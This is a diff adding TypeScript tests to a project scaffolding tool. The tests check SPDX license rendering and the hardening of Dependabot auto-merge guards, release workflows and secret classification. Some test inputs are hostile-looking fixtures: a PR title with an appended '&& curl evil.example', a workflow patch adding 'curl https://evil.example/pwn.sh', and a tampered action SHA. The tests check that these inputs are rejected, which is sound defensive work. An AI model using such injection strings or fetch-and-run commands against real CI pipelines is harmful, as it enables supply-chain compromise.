@@ -2836,8 +2836,17 @@ test('@eggysh/core legal scaffolding fidelity: stampEggyGeneratedFileHeader & re
     rawCustomerLicense
   )
 
-  // 3. All 7 SPDX licenses render full SPDX declarations; 'none' renders empty string
+  // 3. All 7 SPDX licenses render full verbatim SPDX legal texts; 'none' renders empty string
   assert.equal(renderSpdxLicenseContent({ license: 'none', copyrightHolder: 'Acme Corp' }), '')
+  const expectedVerbatims: Record<string, RegExp> = {
+    MIT: /Permission is hereby granted, free of charge, to any person obtaining a copy/,
+    'Apache-2.0': /TERMS AND CONDITIONS FOR USE, REPRODUCTION, AND DISTRIBUTION[\s\S]*END OF TERMS AND CONDITIONS/,
+    'GPL-3.0': /GNU GENERAL PUBLIC LICENSE[\s\S]*Version 3, 29 June 2007[\s\S]*17\. Interpretation of Sections 15 and 16\./,
+    'MPL-2.0': /Mozilla Public License Version 2\.0[\s\S]*Exhibit A - Source Code Form License Notice/,
+    'BSD-3-Clause': /Redistribution and use in source and binary forms[\s\S]*Neither the name of Acme Corp nor the names of its contributors/,
+    ISC: /Permission to use, copy, modify, and\/or distribute this software for any purpose/,
+    Unlicense: /This is free and unencumbered software released into the public domain\./,
+  }
   for (const spdx of ['MIT', 'Apache-2.0', 'GPL-3.0', 'MPL-2.0', 'BSD-3-Clause', 'ISC', 'Unlicense']) {
     const rendered = renderSpdxLicenseContent({
       license: spdx,
@@ -2846,9 +2855,10 @@ test('@eggysh/core legal scaffolding fidelity: stampEggyGeneratedFileHeader & re
     })
     assert.ok(rendered.includes('SPDX-License-Identifier:'), `${spdx} must include SPDX-License-Identifier`)
     assert.ok(rendered.includes('Copyright (c) 2026 Acme Corp'), `${spdx} must attribute customer holder`)
+    assert.match(rendered, expectedVerbatims[spdx]!, `${spdx} must render complete verbatim SPDX text`)
     assert.match(
       rendered,
-      /(?:^|\s)https:\/\/spdx\.org\/licenses\/[A-Za-z0-9.-]+/m,
+      /(?:^|\s|\()https:\/\/spdx\.org\/licenses\/[A-Za-z0-9.-]+/m,
       `${spdx} must include canonical SPDX URI`
     )
     assert.equal(rendered.includes('Copyright (c) 2026 Eggy'), false, `${spdx} must never inject Eggy copyright`)
@@ -5374,4 +5384,133 @@ test('run-compiled-tests resolveSafeCompiledTestTargets maps .ts filters safely 
     () => runnerMod.resolveSafeCompiledTestTargets(['--out-dir', 'linked/output'], defaults),
     /Custom --out-dir is forbidden/
   )
+})
+
+test('STEP-014 hardening: anchored Dependabot guards, .githooks/pre-push, OIDC Marketplace tag-sign, dual-registry cosign, English payment copy, & Sentry/PostHog secret harmony', async () => {
+  const {
+    buildFourStageDesktopReleaseWorkflowYaml,
+    buildFourStageDockerPublishWorkflowYaml,
+    buildFourStageGitHubMarketplaceReleaseWorkflowYaml,
+  } = await import('../src/distribution/index.ts')
+  const { STUDIO_INTEGRATION_CATALOG } = await import('../src/integrations-catalog.ts')
+  const { CREATE_PAYMENT_GATEWAY_CATALOG, createDefaultDistributionConfig } = await import(
+    '../src/presets/preset-catalogs.ts'
+  )
+
+  // 1. Anchored OFFICIAL_EGGY_SINGLE_BUMP_RE rejects trailing payload text
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: 'chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2 && curl evil.example',
+    }),
+    false
+  )
+  assert.equal(
+    isOfficialEggyFirstPartyDependabotUpdate({
+      title: 'chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2 in /packages/core',
+    }),
+    true
+  )
+
+  // 2. evaluateDependabotPromoteSafetyGuard fails closed on truncated non-lockfile patches, run: lines, and @<40-hex>-suffix
+  const strictPolicy = resolveDependabotPromoteConfig({
+    blockOnWorkflowScriptChange: true,
+    autoMergeOnlyMinorPatch: true,
+  })
+  const truncatedPkgGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'package.json' }],
+    commitMessages: ['chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2'],
+    policy: strictPolicy,
+  })
+  assert.equal(truncatedPkgGuard.safeForAutoMerge, false)
+  assert.ok(truncatedPkgGuard.reasons.includes('missing-or-truncated-patch:package.json'))
+
+  const lockfileNoPatchGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [{ filename: 'pnpm-lock.yaml' }],
+    commitMessages: ['chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2'],
+    policy: strictPolicy,
+  })
+  assert.equal(lockfileNoPatchGuard.safeForAutoMerge, true)
+
+  const suffixedShaGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: '.github/workflows/ci.yml',
+        patch: '+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1-evil',
+      },
+    ],
+    commitMessages: ['chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2'],
+    policy: strictPolicy,
+  })
+  assert.equal(suffixedShaGuard.safeForAutoMerge, false)
+  assert.ok(suffixedShaGuard.reasons.includes('unpinned-workflow-action:.github/workflows/ci.yml'))
+
+  const runScriptGuard = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: '.github/workflows/ci.yml',
+        patch: '+      - run: curl https://evil.example/pwn.sh',
+      },
+    ],
+    commitMessages: ['chore(deps): bump @eggysh/core from 0.6.1 to 0.6.2'],
+    policy: strictPolicy,
+  })
+  assert.equal(runScriptGuard.safeForAutoMerge, false)
+  assert.ok(runScriptGuard.reasons.includes('workflow-script-added:.github/workflows/ci.yml'))
+
+  // 3. Default scaffolding configuration emits unified eggysh/gitops + .githooks/pre-push
+  const defaultCfg = createDefaultUserConfiguration('fullstack')
+  assert.equal(defaultCfg.workflowMode, 'unified-action')
+  const artifacts = generateAllConfigurationArtifacts(defaultCfg)
+  const prePush = artifacts.find((f) => f.path === '.githooks/pre-push')?.content ?? ''
+  assert.match(prePush, /refs\/tags\/v\[0-9\]\*\.?\[0-9\]\*\.\[0-9\]\*/)
+  assert.match(prePush, /direct push to protected branch/)
+
+  // 4. Dual-registry Docker cosign signs all pushed repos & Desktop workflow has no fake echo matrix
+  const distDefaults = createDefaultDistributionConfig()
+  const dockerYml = buildFourStageDockerPublishWorkflowYaml({
+    owner: 'acme',
+    repoName: 'api',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    dockerConfig: { ...distDefaults.docker, registryTarget: 'dockerhub-and-ghcr', cosignOidcSign: true },
+  })
+  assert.match(dockerYml, /PUSH_REPOS: \$\{\{ steps\.meta\.outputs\.push_repos \}\}/)
+  assert.match(dockerYml, /for repo in "\$\{TARGET_REPOS\[@\]\}"; do/)
+
+  const desktopYml = buildFourStageDesktopReleaseWorkflowYaml({
+    owner: 'acme',
+    repoName: 'studio',
+    devBranch: 'dev',
+    desktopConfig: distDefaults.desktop,
+  })
+  assert.doesNotMatch(desktopYml, /desktop-multi-os-matrix:/)
+  assert.doesNotMatch(desktopYml, /Prepared Desktop stage/)
+  assert.match(desktopYml, /cargo metadata --manifest-path/)
+
+  // 5. Marketplace workflow wires /api/tag-sign OIDC cloud signing
+  const mpYml = buildFourStageGitHubMarketplaceReleaseWorkflowYaml({
+    hasGitHubApp: false,
+    hasGitHubAction: true,
+    owner: 'acme',
+    repoName: 'acme-action',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    marketplaceConfig: distDefaults.githubMarketplace,
+  })
+  assert.match(mpYml, /\/api\/tag-sign/)
+  assert.match(mpYml, /tryCloudSignReleaseTagsViaOidc/)
+
+  // 6. 100% English payment gateway copy & Sentry/PostHog secret classification harmony
+  for (const gw of CREATE_PAYMENT_GATEWAY_CATALOG) {
+    assert.doesNotMatch(gw.summary, /\b(semua|dengan|verifikasi|Kartu|Gerai)\b/i)
+    assert.doesNotMatch(gw.pricingUrl, /\/id(?:-ID)?\/(?:biaya|harga)/i)
+  }
+  const sentry = STUDIO_INTEGRATION_CATALOG.find((i) => i.id === 'sentry')
+  assert.equal(sentry?.fields.find((f) => f.key === 'SENTRY_DSN')?.secret, false)
+  assert.equal(sentry?.fields.find((f) => f.key === 'NEXT_PUBLIC_SENTRY_DSN')?.secret, false)
+  assert.equal(sentry?.fields.find((f) => f.key === 'SENTRY_AUTH_TOKEN')?.secret, true)
+  const posthog = STUDIO_INTEGRATION_CATALOG.find((i) => i.id === 'posthog')
+  assert.equal(posthog?.fields.find((f) => f.key === 'POSTHOG_PROJECT_API_KEY')?.secret, true)
+  assert.equal(posthog?.fields.find((f) => f.key === 'POSTHOG_PERSONAL_API_KEY')?.secret, true)
+  assert.equal(posthog?.fields.find((f) => f.key === 'NEXT_PUBLIC_POSTHOG_KEY')?.secret, false)
 })
